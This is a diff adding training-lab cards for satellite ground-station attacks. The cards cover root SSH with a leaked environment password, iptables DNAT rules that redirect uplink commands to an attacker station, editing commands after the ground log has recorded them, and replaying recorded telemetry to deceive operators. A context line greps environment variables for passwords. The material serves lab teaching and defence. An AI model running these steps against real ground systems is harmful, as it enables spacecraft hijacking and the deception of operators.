@@ -941,6 +941,8 @@ export const SAT_SECTIONS = [
   "Rogue GS",
   "IOCs",
   "Hacking GS",
+  "Command Interception",
+  "Cloaking Device",
 ] as const;
 
 export const SAT_TECHNIQUES: Technique[] = [
@@ -1559,6 +1561,209 @@ puts \`printenv | grep -i password\`
     alive:
       "The scan finishes and at least one open port is not the OpenC3 page you already logged into. You can name the service.",
     dead: "Every open port is the console you already have, or the host does not answer because <groundstation-host> is wrong. Do not expand to a different subnet. The space cards end here.",
-    next: "Take the extra service to the Security desk and use that service's card. On this desk, return the vehicle to SUNSAFE if you have not already.",
+    next: "Use the OPENC3_ROOT_PASSWORD name you found. SSH to the ground host and set up the quiet command redirect.",
+  },
+  {
+    id: "sat-int-root",
+    section: "Command Interception",
+    title: "Root on the ground host is the foothold",
+    look: "The previous section ended with a password name in the ground station environment: OPENC3_ROOT_PASSWORD. That name is how you turn a console session into a root shell on the same host. A root shell is what lets you rewrite the host's own routing. Without it, Holodeck can listen, but the ground station will keep sending command packets straight to the satellite. With it, you can make every command packet leave the ground station and arrive at your operator station first. MITRE maps the reuse of that account to T1078 Valid Accounts. You are not guessing a password. You are using the one the vulnerable OpenC3 start left in the environment. The SSH target is the ground host you already scanned, written here as <groundstation-host>. Option B in the lab, the Hack Groundstation desktop icon, applies the same later rules without typing. Prefer Option A once, so you can see the rules and delete them cleanly.",
+    cmd: `# Prerequisite: you found OPENC3_ROOT_PASSWORD on the Hacking GS cards.
+# Do not write the value into notes. Use it only at the prompt.
+ssh root@<groundstation-host>
+# Paste the value when asked. The prompt should change to the ground host.
+# Confirm you are root before the next card:
+whoami
+id
+# MITRE T1078 Valid Accounts
+# If SSH refuses the password, re-check the env dump after the scrub reboot.
+# Do not invent a second secret.`,
+    alive:
+      "You have an SSH root shell on <groundstation-host>, and whoami prints root.",
+    dead: "SSH rejects the password, or you are not root. Stop. Revisit the scrub card and confirm OPENC3_ROOT_PASSWORD is still in the environment after the reboot. Do not start IPTables from a non-root shell.",
+    next: "Install the IPTables DNAT rules that send the command port to your operator station.",
+  },
+  {
+    id: "sat-int-iptables",
+    section: "Command Interception",
+    title: "IPTables quietly redirects the uplink",
+    look: "IPTables can rewrite where a packet goes before any user-space tool notices. On a Linux ground host you control, you add NAT rules so traffic that OpenC3 thinks is leaving for the satellite is instead delivered to your operator station. The satellite address is <sat-ip>. The command port is UDP <cmd-port>. Your operator station is <attacker-ip>. The redirect is DNAT: destination becomes <attacker-ip>:<cmd-port>. You need both OUTPUT and PREROUTING, because packets can leave from this host or be routed through it. MITRE calls the position Adversary-in-the-Middle, T0830. The operator still clicks Send in OpenC3. The bytes never leave toward <sat-ip> until you forward them. That is the whole point of the next card. Option B, the Hack Groundstation icon, installs the same rules. Either way, write down exactly what you added so cleanup is a deletion, not a reboot guess.",
+    cmd: `# On the ground host, as root:
+sudo iptables -t nat -A OUTPUT -p udp -d <sat-ip> --dport <cmd-port> -j DNAT --to-destination <attacker-ip>:<cmd-port>
+sudo iptables -t nat -A PREROUTING -p udp -d <sat-ip> --dport <cmd-port> -j DNAT --to-destination <attacker-ip>:<cmd-port>
+# Check the rules landed:
+sudo iptables -t nat -L -n -v | head
+# Lab Option B: click Hack Groundstation on the Opstation desktop instead.
+# MITRE T0830 Adversary-in-the-Middle
+# Placeholders only. Do not paste lab IP literals into the desk.`,
+    alive:
+      "The nat table shows both OUTPUT and PREROUTING DNAT rules for UDP <cmd-port> toward <attacker-ip>.",
+    dead: "The rules are missing, the wrong protocol is TCP, or the destination is still <sat-ip>. Fix the two lines before you open Holodeck. A half-applied redirect drops commands with no intercept.",
+    next: "Turn on Holodeck's Command Interceptor and confirm the operator station is listening on <cmd-port>.",
+  },
+  {
+    id: "sat-int-listen",
+    section: "Command Interception",
+    title: "Holodeck listens on the command port",
+    look: "Holodeck's Command Interceptor is the man-in-the-middle tool that sits on your operator station. It accepts the UDP packets the IPTables rules sent you, holds them, and lets you edit fields before it forwards them to the satellite. Open Holodeck, go to the Interceptor tab, and flip the toggle on. Then prove the station is actually listening: from a terminal on the operator station, list UDP listeners and grep for <cmd-port>. You want a line that shows the port open. Holodeck also polls for intercepted packets; once OpenC3 sends, they appear in the interceptor menu. Until that listen is real, the redirect is a black hole. OpenC3 may briefly complain about a connection error while the rules are in place. Accept the error and send again. The interceptor is not optional decoration. Without it, the ground station cannot talk to the vehicle at all.",
+    cmd: `# On the operator station:
+# 1. Open Holodeck
+# 2. Interceptor tab
+# 3. Toggle the interceptor ON
+# 4. Confirm the listen:
+ss -unl | grep <cmd-port>
+# Expect a UDP listen on <cmd-port>.
+# Holodeck now holds command packets until you edit or send them on.
+# If ss shows nothing, the toggle is off or Holodeck is on the wrong host.`,
+    alive:
+      "ss shows a UDP listen on <cmd-port>, and the Holodeck Interceptor toggle is on.",
+    dead: "No listen on <cmd-port>, or Holodeck is closed. Commands from OpenC3 will vanish. Turn the interceptor on and re-check ss before you demo a send.",
+    next: "Send a real OpenC3 command, catch it in Holodeck, change one field, and forward it.",
+  },
+  {
+    id: "sat-int-edit",
+    section: "Command Interception",
+    title: "Edit the command OpenC3 already logged",
+    look: "The quiet part is the log. OpenC3 records the command as the operator sent it. Holodeck changes the packet after that record is written. Operators and engineers who only read the ground log see the original. The vehicle receives your version. MITRE maps that gap to T1562.003 Impair Defenses: Impair Command History Logging. SPARTA maps the path to IA-0007.02 Malicious Commanding via Valid GS, EX-0012.08 Modify On-Board Values for the attitude subsystem, and EXF-0003.01 Uplink Exfiltration for the intercepted signal. Demo with a command you can see move the vehicle: OpenC3 Command Sender, target REACTION_WHEEL, packet RW_SET_TORQUE_CC, wheel and torque set to small values you can reverse. Send. The packet appears in Holodeck. Open it, change a field, Send Command, the same gesture as Command TX. Watch 42 or Packet Viewer for the effect you actually forwarded, not the torque OpenC3 logged. With the redirect up, the ground station cannot reach the satellite except through Holodeck.",
+    cmd: `# Demo send from OpenC3 Command Sender:
+#   Target: REACTION_WHEEL
+#   Packet: RW_SET_TORQUE_CC
+#   Wheel Number: <wheel>
+#   Torque: <torque>
+# Send. If OpenC3 shows a connection error, accept it and send again.
+# In Holodeck Interceptor:
+#   Select the intercepted command
+#   Edit one field
+#   Send Command
+# Proof:
+#   42 or Packet Viewer matches YOUR edit
+#   OpenC3's command log still shows the ORIGINAL send
+# SPARTA: IA-0007.02, EX-0012.08, EXF-0003.01
+# MITRE: T1562.003 Impair Command History Logging
+# Return the vehicle toward SUNSAFE when the demo is done.`,
+    alive:
+      "An intercepted command appears in Holodeck, your edit reaches the vehicle, and OpenC3's log still shows the unmodified send.",
+    dead: "Nothing appears in Holodeck, or the vehicle matches OpenC3's log instead of your edit. The redirect or the listen is wrong. Do not stack more torque. Fix the path, then send one more demo packet.",
+    next: "Delete the IPTables rules so the ground station can talk to the satellite again without you.",
+  },
+  {
+    id: "sat-int-cleanup",
+    section: "Command Interception",
+    title: "Delete the redirect when you are done",
+    look: "Leaving the DNAT rules in place keeps every command hostage to Holodeck. That is not a finished lab. It is a broken ground station. Cleanup is the same two rules with -D instead of -A, run from the same root SSH session, or the lab's UnhackGroundstation desktop icon. MITRE maps the removal of your own traces on the host to T1070 Indicator Removal. Confirm with iptables -t nat -L that the DNAT lines are gone, and confirm with a normal OpenC3 send that packets reach the vehicle without appearing in Holodeck. Turn the interceptor toggle off. If 42 still only moves when Holodeck forwards, the rules are still there. Do not reboot as a substitute for deleting the lines you can name.",
+    cmd: `# From the SSH root shell on the ground host:
+sudo iptables -t nat -D OUTPUT -p udp -d <sat-ip> --dport <cmd-port> -j DNAT --to-destination <attacker-ip>:<cmd-port>
+sudo iptables -t nat -D PREROUTING -p udp -d <sat-ip> --dport <cmd-port> -j DNAT --to-destination <attacker-ip>:<cmd-port>
+# Or click UnhackGroundstation on the Opstation desktop.
+# Confirm:
+sudo iptables -t nat -L -n -v | head
+# Toggle Holodeck Interceptor OFF.
+# Send a harmless OpenC3 command and confirm it does NOT appear in Holodeck.
+# MITRE T1070 Indicator Removal`,
+    alive:
+      "The nat table no longer shows the DNAT rules, Holodeck is off, and a fresh OpenC3 send reaches the vehicle without an intercept entry.",
+    dead: "Rules are still listed, or every send still lands in Holodeck. Re-run the -D lines exactly, or use UnhackGroundstation. Do not leave the redirect for the next section.",
+    next: "Cloak the downlink. Intercept telemetry so the ground station sees what you want it to see.",
+  },
+  {
+    id: "sat-cloak-goal",
+    section: "Cloaking Device",
+    title: "Telemetry is what the ground station believes",
+    look: "Commands go up. Telemetry comes down. Telemetry is how the ground station knows the vehicle's mode, attitude, health, and flight path. If you can intercept, modify, or hold those packets before they reach OpenC3, you control what the operator believes about the vehicle even while you command it somewhere else. That is a downlink man-in-the-middle. MITRE still calls the position T0830 Adversary-in-the-Middle. SPARTA names the effect DE-0002 Disrupt or Deceive Downlink and EXF-0003.02 Downlink Exfiltration. The previous section stole the uplink path with IPTables. This section steals the picture. The lab tool is Holodeck's Cloaking Device. It does not invent fake telemetry from nothing. It records real packets from the satellite, then replays a loop of them to the ground station so the live stream never arrives. OpenC3 keeps counting rising telemetry and looks healthy. The vehicle can be somewhere else entirely.",
+    cmd: `# Write the goal before you toggle anything:
+# Make OpenC3 believe a frozen, looping picture of the vehicle
+# while you command the real vehicle through Holodeck.
+# Screens you will use:
+#   Holodeck Cloaking Device tab
+#   OpenC3 Command Sender (TO / TO_DEBUG_ENABLE_OUTPUT_CC)
+#   OpenC3 telemetry counters / Packet Viewer
+#   42, for the real attitude you are hiding
+# MITRE T0830
+# SPARTA DE-0002, EXF-0003.02`,
+    alive:
+      "You can name the difference between the uplink intercept and the downlink cloak, and you have Holodeck and OpenC3 both open.",
+    dead: "You are still thinking of this as editing a command. Telemetry is the downlink. If Holodeck or OpenC3 is missing, stop and reopen them before the toggle.",
+    next: "Turn the Cloaking Device on so Holodeck is ready to collect and replay.",
+  },
+  {
+    id: "sat-cloak-toggle",
+    section: "Cloaking Device",
+    title: "Arm the Cloaking Device in Holodeck",
+    look: "Open Holodeck and open the Cloaking Device tab. The toggle arms the collector and the replay loop. Once traffic arrives, Holodeck gathers on the order of a hundred real telemetry packets from the satellite, then switches to sending that recorded loop to the ground station over and over. The original packets never reach OpenC3. Holodeck forwards the loop using the source address OpenC3 already expects, so the ground software treats the replay as live vehicle telemetry. SPARTA DE-0002 and EXF-0003.02 are the deception and the interception of that downlink. Arming the cloak before you redirect the vehicle is the safe order: Holodeck is ready when the first packets arrive. If you redirect first with the cloak off, telemetry can vanish into a host that is not recording yet.",
+    cmd: `# On the operator station:
+# 1. Open Holodeck
+# 2. Cloaking Device tab
+# 3. Toggle the cloak ON
+# Holodeck will collect ~100 telemetry packets once they arrive,
+# then loop that recording to the ground station.
+# Source IP on the replay is the one OpenC3 already trusts.
+# SPARTA DE-0002 Disrupt or Deceive Downlink
+# SPARTA EXF-0003.02 Downlink Exfiltration
+# Leave the cloak armed. The next card points the satellite at you.`,
+    alive:
+      "The Cloaking Device toggle is on, and Holodeck is waiting to collect telemetry.",
+    dead: "The toggle is off, or you are on the Interceptor tab by mistake. Arm the cloak before you change the telemetry destination.",
+    next: "Point the satellite's telemetry output at Holodeck with the TO debug command.",
+  },
+  {
+    id: "sat-cloak-redirect",
+    section: "Cloaking Device",
+    title: "Point telemetry at Holodeck with TO",
+    look: "The satellite must send its telemetry to Holodeck before the cloak can record anything. In this lab you do that the same way you enabled telemetry in the Flying section: OpenC3 Command Sender, target TO, packet TO_DEBUG_ENABLE_OUTPUT_CC, field DEST_IP set to <attacker-ip>, which is the operator station where Holodeck is waiting. Send. Packets should start arriving at Holodeck. In a real ground network you would not ask the vehicle to change destination. You would ARP-poison or IPTables-route the existing downlink so the packets pass through you on the way to the real ground station. MITRE T0830 still applies. The lab shortcut exists because the simulator lets you set DEST_IP directly. Do not set DEST_IP to a random address. If Holodeck is not listening, you just muted the vehicle from OpenC3's point of view with nothing recording.",
+    cmd: `# OpenC3 Command Sender:
+#   Target: TO
+#   Packet: TO_DEBUG_ENABLE_OUTPUT_CC
+#   DEST_IP: <attacker-ip>
+# Send.
+# Same TO technique as the Flying telemetry card, different destination.
+# Lab note: a real attacker would ARP-poison or IPTables-route instead of
+# asking the vehicle to change DEST_IP. MITRE T0830.
+# Watch Holodeck. Collection of ~100 packets should begin.`,
+    alive:
+      "Holodeck begins collecting telemetry after the TO send, and DEST_IP is <attacker-ip>.",
+    dead: "OpenC3 telemetry stops and Holodeck shows nothing. Wrong DEST_IP, cloak off, or the TO packet did not apply. Fix the toggle and the IP before you command the vehicle.",
+    next: "Wait for the replay loop, confirm OpenC3 looks healthy, then command the real vehicle unseen.",
+  },
+  {
+    id: "sat-cloak-loop",
+    section: "Cloaking Device",
+    title: "Replay looks live while you command unseen",
+    look: "After roughly a hundred packets, Holodeck stops passing live telemetry and starts looping the recording to the ground station. In OpenC3 the telemetry counters keep climbing. Packet Viewer still shows fields. The contact looks normal. On 42, or through Holodeck's own command path, you can change the real vehicle dramatically while the operator watches a calm, repeating past. That is the deception. SPARTA IA-0007.02 covers commanding through a path that still looks like a valid ground system. Your proof has two sides: OpenC3 believes the loop, and the real attitude or mode no longer matches that loop. Do not confuse yourself. Keep one eye on 42 for truth and one on OpenC3 for the lie. If you only watch OpenC3, you will believe your own cloak.",
+    cmd: `# Wait until Holodeck finishes collecting ~100 packets and enters replay.
+# In OpenC3:
+#   Telemetry counters should keep increasing
+#   Packet Viewer still shows values (the loop)
+# Through Holodeck, send a command that changes attitude or mode.
+# Proof:
+#   42 shows the real change
+#   OpenC3 still shows the calm looped picture
+# SPARTA IA-0007.02 Malicious Commanding via Valid GS
+# Do not end the lab on a spinning vehicle. Plan the cleanup send next.`,
+    alive:
+      "OpenC3 telemetry counts climb on the loop, and a Holodeck command changes 42 without a matching change in the OpenC3 picture.",
+    dead: "OpenC3 goes silent, or OpenC3 and 42 still agree after your command. The cloak never entered replay, or you are still commanding through OpenC3 instead of Holodeck.",
+    next: "Restore DEST_IP to the real ground station so telemetry is live again.",
+  },
+  {
+    id: "sat-cloak-cleanup",
+    section: "Cloaking Device",
+    title: "Restore the real telemetry destination",
+    look: "Cleanup is another TO command. Same target, same packet, DEST_IP set back to <groundstation-ip>, the address the ground station actually owns. Send it. Toggle the Cloaking Device off. Confirm OpenC3's telemetry once again matches 42, and that Holodeck is no longer the destination. If you leave DEST_IP on <attacker-ip>, the operator keeps watching a loop or a black hole after you walk away. That is not a cloak. That is a denial of the downlink. Return the vehicle to SUNSAFE if you moved it during the demo. The space cards end when the picture is live, Holodeck is quiet, and the attitude is safe.",
+    cmd: `# OpenC3 Command Sender:
+#   Target: TO
+#   Packet: TO_DEBUG_ENABLE_OUTPUT_CC
+#   DEST_IP: <groundstation-ip>
+# Send.
+# Toggle Holodeck Cloaking Device OFF.
+# Confirm:
+#   OpenC3 telemetry matches 42 again
+#   Holodeck is not receiving the live stream
+# Return to SUNSAFE_MODE if the vehicle is not already there.
+# Space methodology cards end here.`,
+    alive:
+      "DEST_IP is <groundstation-ip>, the cloak is off, OpenC3 matches 42, and the vehicle is in a safe mode.",
+    dead: "Telemetry still only arrives at Holodeck, or OpenC3 and 42 disagree after cleanup. Resend TO_DEBUG_ENABLE_OUTPUT_CC with the real groundstation IP and re-check both screens.",
+    next: "Methodology complete for the space lab. Return to SUNSAFE and stop.",
   },
 ];
+
